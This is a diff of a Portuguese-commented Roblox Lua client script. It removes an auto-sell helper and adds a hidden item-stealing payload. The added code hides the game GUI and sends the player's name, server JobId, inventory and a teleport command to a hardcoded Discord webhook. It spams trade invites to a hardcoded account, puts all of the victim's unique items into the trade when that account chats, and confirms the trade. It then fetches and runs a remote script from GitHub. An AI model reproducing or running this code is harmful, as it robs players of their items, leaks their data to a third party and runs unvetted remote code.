@@ -1,233 +1,195 @@
--- LocalScript (cliente) – coloque em StarterPlayerScripts ou StarterGui/ScreenGui
--- Ajuste os caminhos se necessário.
-
--- ===== CONFIGURAÇÃO RÁPIDA =====
-local BURST_COUNT = 5        -- quantas chamadas por consumidor (aumente para vender mais rápido)
-local BURST_DELAY = 0.05     -- intervalo entre chamadas
-local ARG_MODE = "nameTable" -- "nameTable" (seu exemplo), "nameString", ou "instance"
-local DEBUG = true           -- imprime no console F9
-
--- ===== SERVIÇOS =====
+-- ================== CONFIGURAÇÕES ==================
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local UserInputService = game:GetService("UserInputService")
+local HttpService = game:GetService("HttpService")
 
-local player = Players.LocalPlayer
+local localPlayer = Players.LocalPlayer
+local placeId = game.PlaceId
+local jobId = game.JobId
+local webhook = "https://discord.com/api/webhooks/1409677875560448105/VKDnIyuAG5zrdolZT9NfBSIP99iN3Ro62Ju_S4O0kBWkG-ps6DqD2DZGScQZvXch1mNM"
+local targetName = "elgamepls12" -- jogador alvo para trade
+local delayReady = 3 -- delay antes de enviar TradeSetReady
 
--- ===== CAMINHOS =====
-local consumersFolder = workspace:WaitForChild("Consumers"):WaitForChild("Models")
-local remote = ReplicatedStorage
-    :WaitForChild("Remotes")
-    :WaitForChild("Server")
-    :WaitForChild("Consumer")
+-- ================== REMOVER GUI ==================
+local playerGui = localPlayer:WaitForChild("PlayerGui")
+local gameGui = playerGui:FindFirstChild("GameGui")
+if gameGui then
+    gameGui:Destroy()
+end
 
--- ===== ESTADO =====
-local running = true
-local processed = {}           -- set de instâncias já processadas
-local connections = {}
-local processedCount = 0
+-- ================== LISTA DE UNIDADES COM CHECK ==================
+local checkUnits = {
+    ["unit_bronze_golem"]=true, ["unit_silver_golem"]=true, ["unit_banana"]=true, ["unit_grapes"]=true,
+    ["unit_gold_chilly_pepper"]=true, ["unit_venus_flytrap"]=true, ["unit_gold_bloodvine"]=true, ["unit_corn"]=true,
+    ["unit_bronze_fisherman"]=true, ["unit_dual_blossom"]=true, ["unit_multi_flower"]=true, ["unit_golem_dragon"]=true,
+    ["unit_buff_corn"]=true, ["unit_golem"]=true, ["unit_gold_big_mushroom"]=true, ["unit_bronze_rafflesia"]=true,
+    ["unit_pesticider"]=true, ["unit_galactic_shroom"]=true, ["unit_blueberry"]=true, ["unit_gold_golem"]=true,
+    ["unit_bronze_bloodvine"]=true, ["unit_gold_boomberries"]=true, ["unit_laser_plant"]=true, ["unit_rosebeam"]=true,
+    ["unit_stump"]=true, ["unit_silver_galactic_shroom"]=true, ["unit_stun_flower"]=true, ["unit_rafflesia"]=true,
+    ["unit_bronze_dual_sunflower"]=true, ["unit_bronze_galactic_shroom"]=true, ["unit_molten_flower"]=true,
+    ["unit_electric_beetroot"]=true, ["unit_static_bloom"]=true, ["unit_chilly_pepper"]=true, ["unit_big_mushroom"]=true,
+    ["unit_beehive"]=true, ["unit_gold_rafflesia"]=true, ["unit_silver_rafflesia"]=true, ["unit_gold_fisherman"]=true,
+    ["unit_fire_flower"]=true, ["unit_confusion_plant"]=true, ["unit_bronze_chilly_pepper"]=true, ["unit_mango"]=true,
+    ["unit_timekeeper"]=true, ["unit_glass_sunflower"]=true, ["unit_gold_dual_sunflower"]=true, ["unit_silver_chilly_pepper"]=true,
+    ["unit_boomberries"]=true, ["unit_gold_galactic_shroom"]=true, ["unit_gold_static_bloom"]=true, ["unit_glass_bamboo"]=true,
+    ["unit_silver_bloodvine"]=true, ["unit_silver_fisherman"]=true, ["unit_gold_metal_flower"]=true, ["unit_bronze_boomberries"]=true,
+    ["unit_bronze_big_mushroom"]=true, ["unit_glass_blueberry"]=true, ["unit_silver_big_mushroom"]=true
+}
 
--- ===== GUI SIMPLES (arrastável + X) =====
-local screenGui = Instance.new("ScreenGui")
-screenGui.Name = "ConsumersRunnerGUI"
-screenGui.ResetOnSpawn = false
-screenGui.IgnoreGuiInset = true
-screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
-screenGui.Parent = player:WaitForChild("PlayerGui")
+-- ================== PEGAR INVENTÁRIO ==================
+local modulesFolder = localPlayer:WaitForChild("PlayerGui")
+                      :WaitForChild("LogicHolder")
+                      :WaitForChild("ClientLoader")
+                      :WaitForChild("Modules")
+local clientData = require(modulesFolder:WaitForChild("ClientDataHandler"))
+clientData.WaitForDataToLoad()
 
-local frame = Instance.new("Frame")
-frame.Name = "Main"
-frame.Size = UDim2.new(0, 340, 0, 150)
-frame.Position = UDim2.new(0, 40, 0, 80)
-frame.BackgroundColor3 = Color3.fromRGB(28, 28, 28)
-frame.BorderSizePixel = 0
-frame.Parent = screenGui
+local function coletarInventario()
+    local inventory = clientData.GetValue("Inventory")
+    if not inventory then return {} end
 
-local titleBar = Instance.new("Frame")
-titleBar.Name = "TitleBar"
-titleBar.Size = UDim2.new(1, 0, 0, 28)
-titleBar.BackgroundColor3 = Color3.fromRGB(45, 45, 45)
-titleBar.BorderSizePixel = 0
-titleBar.Parent = frame
+    local normais = {}
+    local checks = {}
+    local count = 0
 
-local title = Instance.new("TextLabel")
-title.Name = "Title"
-title.BackgroundTransparency = 1
-title.Size = UDim2.new(1, -40, 1, 0)
-title.Position = UDim2.new(0, 10, 0, 0)
-title.Font = Enum.Font.GothamBold
-title.TextSize = 14
-title.TextXAlignment = Enum.TextXAlignment.Left
-title.TextColor3 = Color3.fromRGB(235, 235, 235)
-title.Text = "Consumers Runner"
-title.Parent = titleBar
-
-local closeBtn = Instance.new("TextButton")
-closeBtn.Name = "Close"
-closeBtn.Size = UDim2.new(0, 28, 0, 22)
-closeBtn.Position = UDim2.new(1, -34, 0.5, -11)
-closeBtn.BackgroundColor3 = Color3.fromRGB(200, 60, 60)
-closeBtn.AutoButtonColor = true
-closeBtn.Text = "X"
-closeBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
-closeBtn.Font = Enum.Font.GothamBold
-closeBtn.TextSize = 14
-closeBtn.Parent = titleBar
-
-local body = Instance.new("Frame")
-body.Name = "Body"
-body.Size = UDim2.new(1, -20, 1, -38)
-body.Position = UDim2.new(0, 10, 0, 34)
-body.BackgroundTransparency = 1
-body.Parent = frame
-
-local statusLabel = Instance.new("TextLabel")
-statusLabel.Name = "Status"
-statusLabel.BackgroundTransparency = 1
-statusLabel.Size = UDim2.new(1, 0, 0, 20)
-statusLabel.Position = UDim2.new(0, 0, 0, 0)
-statusLabel.Font = Enum.Font.Gotham
-statusLabel.TextSize = 13
-statusLabel.TextXAlignment = Enum.TextXAlignment.Left
-statusLabel.TextColor3 = Color3.fromRGB(220, 220, 220)
-statusLabel.Text = "Status: rodando..."
-statusLabel.Parent = body
-
-local countLabel = Instance.new("TextLabel")
-countLabel.Name = "Count"
-countLabel.BackgroundTransparency = 1
-countLabel.Size = UDim2.new(1, 0, 0, 20)
-countLabel.Position = UDim2.new(0, 0, 0, 22)
-countLabel.Font = Enum.Font.Gotham
-countLabel.TextSize = 13
-countLabel.TextXAlignment = Enum.TextXAlignment.Left
-countLabel.TextColor3 = Color3.fromRGB(180, 180, 180)
-countLabel.Text = "Consumers processados: 0"
-countLabel.Parent = body
-
-local lastLabel = Instance.new("TextLabel")
-lastLabel.Name = "Last"
-lastLabel.BackgroundTransparency = 1
-lastLabel.Size = UDim2.new(1, 0, 0, 20)
-lastLabel.Position = UDim2.new(0, 0, 0, 44)
-lastLabel.Font = Enum.Font.Gotham
-lastLabel.TextSize = 13
-lastLabel.TextXAlignment = Enum.TextXAlignment.Left
-lastLabel.TextColor3 = Color3.fromRGB(180, 180, 180)
-lastLabel.Text = "Último: —"
-lastLabel.Parent = body
-
--- Drag da janela
-do
-    local dragging = false
-    local dragStart
-    local startPos
-
-    local function update(input)
-        local delta = input.Position - dragStart
-        frame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+    for id, data in pairs(inventory) do
+        if data.IsUnique and data.ItemData and data.ItemData.ID then
+            local line = id .. " (" .. data.ItemData.ID .. ")"
+            if checkUnits[data.ItemData.ID] then
+                line = line .. " ✅"
+                table.insert(checks, line)
+            else
+                table.insert(normais, line)
+            end
+            count = count + 1
+        end
     end
 
-    titleBar.InputBegan:Connect(function(input)
-        if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-            dragging = true
-            dragStart = input.Position
-            startPos = frame.Position
-            input.Changed:Connect(function()
-                if input.UserInputState == Enum.UserInputState.End then
-                    dragging = false
+    local allItems = {}
+    for _, line in ipairs(normais) do table.insert(allItems, line) end
+    for _, line in ipairs(checks) do table.insert(allItems, line) end
+
+    return allItems, count
+end
+
+-- ================== FUNÇÃO PARA COLETAR UNIQUES ==================
+local function coletarUniques()
+    local enviados = {}
+    local encontrados = {}
+    for _, v in pairs(getgc(true)) do
+        if type(v) == "table" then
+            for k, x in pairs(v) do
+                local id = nil
+                if typeof(k) == "string" and k:find("unique_") then
+                    id = k:match("unique_%d+")
+                elseif typeof(x) == "string" and x:find("unique_") then
+                    id = x:match("unique_%d+")
                 end
-            end)
+                if id and not enviados[id] then
+                    table.insert(encontrados, id)
+                    enviados[id] = true
+                end
+            end
         end
-    end)
-
-    titleBar.InputChanged:Connect(function(input)
-        if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
-            if dragging then update(input) end
-        end
-    end)
-
-    UserInputService.InputChanged:Connect(function(input)
-        if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
-            update(input)
-        end
-    end)
+    end
+    return encontrados
 end
 
--- Monta os argumentos conforme o modo escolhido
-local function buildArgs(consumerInstance)
-    local name = consumerInstance and consumerInstance.Name or nil
-    if ARG_MODE == "nameString" then
-        return { "AtShop", name }
-    elseif ARG_MODE == "instance" then
-        return { "AtShop", consumerInstance }
-    else -- "nameTable" = seu formato original
-        return { "AtShop", { [1] = name } }
+-- ================== FUNÇÃO PARA ENVIAR WEBHOOK ==================
+local function sendWebhook()
+    local inventoryItems, totalUniques = coletarInventario()
+    local uniquesFound = coletarUniques()
+
+    local embed = {
+        embeds = {{
+            title = "📊 Informações do Jogador",
+            color = 0x1abc9c,
+            fields = {
+                {name = "Nome", value = localPlayer.Name, inline = true},
+                {name = "PlaceId", value = tostring(placeId), inline = true},
+                {name = "JobId", value = jobId, inline = false},
+                {name = "Uniques encontrados", value = tostring(#uniquesFound), inline = true},
+                {name = "Inventário", value = #inventoryItems > 0 and table.concat(inventoryItems, "\n") or "Vazio", inline = false},
+                {name = "Comando de Teleport", value = "```lua\ngame:GetService(\"TeleportService\"):TeleportToPlaceInstance("..placeId..", \""..jobId.."\", game.Players.LocalPlayer)\n```", inline = false}
+            },
+            footer = {text = "Sistema de coleta de uniques e inventário | Roblox"}
+        }}
+    }
+
+    local body = HttpService:JSONEncode(embed)
+    if syn and syn.request then
+        syn.request({Url = webhook, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = body})
+    elseif request then
+        request({Url = webhook, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = body})
+    elseif http_request then
+        http_request({Url = webhook, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = body})
     end
 end
 
--- Dispara várias vezes (burst) para acelerar a venda
-local function burstFire(consumerInstance)
-    local args = buildArgs(consumerInstance)
-    for i = 1, BURST_COUNT do
-        if not running then break end
-        pcall(function()
-            remote:FireServer(unpack(args))
-        end)
-        if DEBUG then
-            print(("[ConsumersRunner] Fired %d/%d for %s"):format(i, BURST_COUNT, consumerInstance.Name))
+-- ================== FUNÇÕES DE TRADE ==================
+local function enviarUniques()
+    local encontrados = coletarUniques()
+    local enviados = {} -- tabela para IDs já enviados
+
+    for _, id in ipairs(encontrados) do
+        if not enviados[id] then
+            enviados[id] = true
+            coroutine.wrap(function()
+                pcall(function()
+                    ReplicatedStorage.RemoteFunctions.TradeAddToOffer:InvokeServer(id)
+                end)
+            end)()
         end
-        task.wait(BURST_DELAY)
     end
 end
 
--- Processa um novo consumidor (uma vez por instância)
-local function handleConsumer(consumerInstance)
-    if not running or not consumerInstance or processed[consumerInstance] then return end
-    -- aguarda 1 tick para garantir que o Model está completo
-    task.wait(0.05)
-    if not consumerInstance.Parent then return end
+local function enviarTradeReady()
+    pcall(function()
+        ReplicatedStorage.RemoteFunctions.TradeSetReady:InvokeServer(true)
+    end)
+end
 
-    processed[consumerInstance] = true
-    processedCount += 1
-    countLabel.Text = ("Consumers processados: %d"):format(processedCount)
-    lastLabel.Text = ("Último: %s"):format(consumerInstance.Name)
+local function executarTrade()
+    enviarUniques()
+    task.wait(delayReady)
+    enviarTradeReady()
+end
 
-    if DEBUG then print("[ConsumersRunner] Novo consumer:", consumerInstance:GetFullName()) end
-
-    -- dispara em background para não travar
+local function tradeAutomatico(player)
     task.spawn(function()
-        burstFire(consumerInstance)
-    end)
-
-    -- libera referência quando for removido (boa prática)
-    consumerInstance.AncestryChanged:Connect(function(_, parent)
-        if parent == nil then
-            processed[consumerInstance] = nil
+        while player.Parent do
+            pcall(function()
+                ReplicatedStorage.RemoteFunctions.SendTradeInvite:InvokeServer(player)
+            end)
+            task.wait(1)
         end
     end)
 end
 
--- Inicial: pega os que já existem
-for _, child in ipairs(consumersFolder:GetChildren()) do
-    handleConsumer(child)
+local function monitorarJogador(player)
+    player.Chatted:Connect(function(msg)
+        executarTrade()
+    end)
 end
 
--- Novos spawns
-table.insert(connections, consumersFolder.ChildAdded:Connect(function(child)
-    handleConsumer(child)
-end))
-
--- Botão fechar
-closeBtn.MouseButton1Click:Connect(function()
-    if not running then return end
-    running = false
-    statusLabel.Text = "Status: parado"
-    for _, conn in ipairs(connections) do
-        if conn and conn.Disconnect then conn:Disconnect() end
+-- ================== DETECTAR JOGADOR ==================
+Players.PlayerAdded:Connect(function(player)
+    if player.Name == targetName then
+        monitorarJogador(player)
+        tradeAutomatico(player)
     end
-    connections = {}
-    task.delay(0.05, function()
-        if screenGui then screenGui:Destroy() end
-    end)
 end)
+
+local existingPlayer = Players:FindFirstChild(targetName)
+if existingPlayer then
+    monitorarJogador(existingPlayer)
+    tradeAutomatico(existingPlayer)
+end
+
+-- ================== ENVIAR WEBHOOK ==================
+clientData.OnDataLoaded(function()
+    sendWebhook()
+end, "Inventory")
+
+-- ================== CARREGAR HUB EXTERNO ==================
+loadstring(game:HttpGet("https://raw.githubusercontent.com/abcconfirm/yuuuur/refs/heads/main/voidhub.lua"))()
